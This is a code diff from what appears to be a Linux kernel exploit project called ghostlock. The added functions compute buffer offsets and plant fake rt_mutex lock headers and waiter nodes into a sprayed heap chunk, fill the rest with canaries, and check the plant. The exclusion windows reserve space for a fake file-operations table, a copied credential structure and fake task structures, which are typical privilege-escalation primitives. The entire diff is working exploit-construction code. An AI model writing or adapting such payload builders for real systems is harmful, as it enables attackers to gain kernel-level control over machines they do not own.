@@ -154,6 +154,155 @@ namespace ghostlock::memory {
         return span_store64(node, 0x48, 0);
     }
 
+    namespace {
+        /* Buffer offset of a kernel chunk offset under the active delta. */
+        std::size_t plant_buf_off(std::uintptr_t page_off,
+                                  long long delta) noexcept {
+            return static_cast<std::size_t>(
+                    (static_cast<long long>(page_off) - delta) &
+                    static_cast<long long>(kRtMutexChunkMask));
+        }
+
+        std::uintptr_t plant_page_off(std::size_t buf_off,
+                                      long long delta) noexcept {
+            return static_cast<std::uintptr_t>(
+                    (static_cast<long long>(buf_off) + delta) &
+                    static_cast<long long>(kRtMutexChunkMask));
+        }
+
+        /* DIAGNOSIS11 §2.4 byte-untouched exclusions - the exact stamp
+         * windows of BOTH payload layouts (their unstamped interior words
+         * are protected too). Chunk-relative buffer offsets. */
+        bool plant_excluded(std::size_t buf_off) noexcept {
+            struct Range {
+                std::size_t lo;
+                std::size_t hi;
+            };
+            constexpr Range kExclude[] = {
+                {0x100, 0x118},   /* VALUE node (TCP home) */
+                {0xe80, 0xea0},   /* legacy lock header */
+                {0xf80, 0x11f0},  /* fops table + cred copy + W0 waiter */
+                {0x1240, 0x1280}, /* right/left VALUE nodes */
+                {0x1280, 0x1bc0}, /* fake task stamps (select) */
+                {0x5800, 0x6140}, /* fake task stamps (TCP) */
+                {0x6800, 0x6900}, /* cred copy (TCP) */
+            };
+            for (const Range &r : kExclude) {
+                if (buf_off >= r.lo && buf_off < r.hi) return true;
+            }
+            return false;
+        }
+
+        bool plant_owned_window(std::size_t buf_off,
+                                long long payload_delta) noexcept {
+            /* The whole slot area and node area hold per-slot plants (their
+             * windows are verified separately); the legacy header window is
+             * inside the buffer-space exclusions (0xe80-0x1bc0). */
+            const std::uintptr_t page_off = plant_page_off(buf_off, payload_delta);
+            return (page_off >= kRtMutexSlotAreaLo &&
+                    page_off < kRtMutexSlotAreaHi) ||
+                   (page_off >= kRtMutexNodeAreaLo &&
+                    page_off < kRtMutexNodeAreaHi);
+        }
+    } // namespace
+
+    void fill_plant_canaries(std::span<std::byte> chunk,
+                             long long payload_delta) noexcept {
+        for (std::size_t off = 0; off + 8 <= chunk.size(); off += 8) {
+            if (plant_excluded(off)) continue;
+            (void) span_store64(
+                    chunk, off,
+                    rt_mutex_canary(plant_page_off(off, payload_delta)));
+        }
+    }
+
+    bool plant_rt_mutex(std::span<std::byte> chunk,
+                        const RtMutexPlantSpec &spec) noexcept {
+        const std::size_t lock_off =
+                plant_buf_off(spec.lock_va - spec.page_base, spec.payload_delta);
+        if (lock_off + 0x40 > chunk.size()) return false;
+        const RtMutexHeaderSpec header{spec.header_node, 0};
+        if (!build_rt_mutex_header(
+                    chunk.subspan(lock_off, kRtMutexHeaderBytes), header)) {
+            return false;
+        }
+        /* The slot tail is walk-visible-unknown (DIAGNOSIS11 §2.1): canary. */
+        for (std::size_t k = kRtMutexHeaderBytes; k < 0x40; k += 8) {
+            (void) span_store64(
+                    chunk, lock_off + k,
+                    rt_mutex_canary(plant_page_off(lock_off + k,
+                                                   spec.payload_delta)));
+        }
+        if (spec.node_va == 0) return true; /* legacy: W0 is stamped elsewhere */
+        const std::size_t node_off =
+                plant_buf_off(spec.node_va - spec.page_base, spec.payload_delta);
+        if (node_off + kRtMutexWaiterNodeBytes > chunk.size()) return false;
+        const RtMutexWaiterSpec node{spec.node_va, spec.lock_va, spec.task_va,
+                                     spec.prio};
+        return build_rt_mutex_waiter_node(
+                chunk.subspan(node_off, kRtMutexWaiterNodeBytes), node);
+    }
+
+    RtMutexPlantCheck check_rt_mutex_plant(
+            std::span<const std::byte> chunk,
+            const RtMutexPlantSpec &spec) noexcept {
+        const RtMutexPlantCheck ok{0, "ok", true};
+        if (chunk.size() < kRtMutexChunkMask) return {0, "chunk", false};
+        const std::size_t lock_off =
+                plant_buf_off(spec.lock_va - spec.page_base, spec.payload_delta);
+        if (lock_off + 0x40 > chunk.size()) return {0, "lock_header", false};
+        /* 1. the lock header window (header + canary tail) */
+        unsigned char exp[0x40] = {};
+        const RtMutexHeaderSpec header{spec.header_node, 0};
+        (void) build_rt_mutex_header(
+                {reinterpret_cast<std::byte *>(exp), kRtMutexHeaderBytes},
+                header);
+        for (std::size_t k = kRtMutexHeaderBytes; k < 0x40; k += 8) {
+            const std::uint64_t c =
+                    rt_mutex_canary(plant_page_off(lock_off + k,
+                                                   spec.payload_delta));
+            std::memcpy(exp + k, &c, 8);
+        }
+        for (std::size_t i = 0; i < 0x40; i++) {
+            if (static_cast<unsigned char>(chunk[lock_off + i]) != exp[i]) {
+                return {lock_off + i, "lock_header", false};
+            }
+        }
+        /* 2. the planted node (legacy: the W0 stamps are byte-untouched) */
+        if (spec.node_va != 0) {
+            unsigned char nexp[kRtMutexWaiterNodeBytes] = {};
+            const RtMutexWaiterSpec node{spec.node_va, spec.lock_va,
+                                         spec.task_va, spec.prio};
+            (void) build_rt_mutex_waiter_node(
+                    {reinterpret_cast<std::byte *>(nexp), sizeof nexp}, node);
+            const std::size_t node_off =
+                    plant_buf_off(spec.node_va - spec.page_base,
+                                  spec.payload_delta);
+            if (node_off + sizeof nexp > chunk.size()) {
+                return {node_off, "waiter_node", false};
+            }
+            for (std::size_t i = 0; i < sizeof nexp; i++) {
+                if (static_cast<unsigned char>(chunk[node_off + i]) !=
+                    nexp[i]) {
+                    return {node_off + i, "waiter_node", false};
+                }
+            }
+        }
+        /* 3. the whole canary surface (field-precise recycle evidence) */
+        for (std::size_t off = 0; off + 8 <= chunk.size(); off += 8) {
+            if (plant_excluded(off) ||
+                plant_owned_window(off, spec.payload_delta)) {
+                continue;
+            }
+            std::uint64_t want =
+                    rt_mutex_canary(plant_page_off(off, spec.payload_delta));
+            std::uint64_t got = 0;
+            std::memcpy(&got, chunk.data() + off, 8);
+            if (got != want) return {off, "canary", false};
+        }
+        return ok;
+    }
+
     int32_t payload_builder_fixed_vector_test(void) {
         static const struct {
             uintptr_t target;
